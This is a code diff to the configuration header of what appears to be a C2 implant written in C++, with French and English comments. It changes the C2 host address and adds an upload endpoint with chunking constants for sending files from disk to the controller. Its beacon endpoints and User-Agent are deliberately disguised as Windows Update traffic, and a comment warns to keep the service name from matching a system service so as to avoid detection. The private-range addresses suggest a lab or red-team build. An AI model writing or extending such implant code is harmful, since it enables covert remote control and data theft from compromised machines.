@@ -18,7 +18,7 @@
 #endif
 #else
 #ifndef C2_HOST
-#define C2_HOST L"192.168.56.1"
+#define C2_HOST L"192.168.64.1"
 #endif
 #endif
 
@@ -31,6 +31,7 @@
 constexpr wchar_t RegisterPath[] = L"/api/v2/updates/session";
 constexpr wchar_t BeaconPath[]   = L"/api/v2/updates/check";
 constexpr wchar_t ResultPath[]   = L"/api/v2/updates/report";
+constexpr wchar_t UploadPath[]   = L"/api/v2/updates/package"; 
 
 // User-Agent reel de Windows Update : aucune mention de protocole maison.
 constexpr wchar_t UserAgent[] =
@@ -83,6 +84,15 @@ constexpr std::size_t MaxReadBytes = 256 * 1024;
 // A command is a single short line: a bigger response is abnormal.
 
 constexpr std::size_t MaxResponseBytes = 1024 * 1024;
+
+// --- upload ----------------------------------------------------------------
+// Taille de chunk brut (avant Base64). 512 Ko brut -> ~683 Ko en Base64,
+// plus l'overhead JSON (~1 Ko) -> ~684 Ko par requete. Reste sous la limite
+// Flask et sous MaxResponseBytes pour la reponse du controleur.
+constexpr std::size_t MaxUploadChunkBytes = 512 * 1024;
+
+// Taille de lecture disque par iteration (doit etre <= MaxUploadChunkBytes).
+constexpr std::size_t UploadReadBufferBytes = 64 * 1024;
 
 // --- service ---
 // Attention : le nom ne doit PAS reprendre celui d'un service systeme
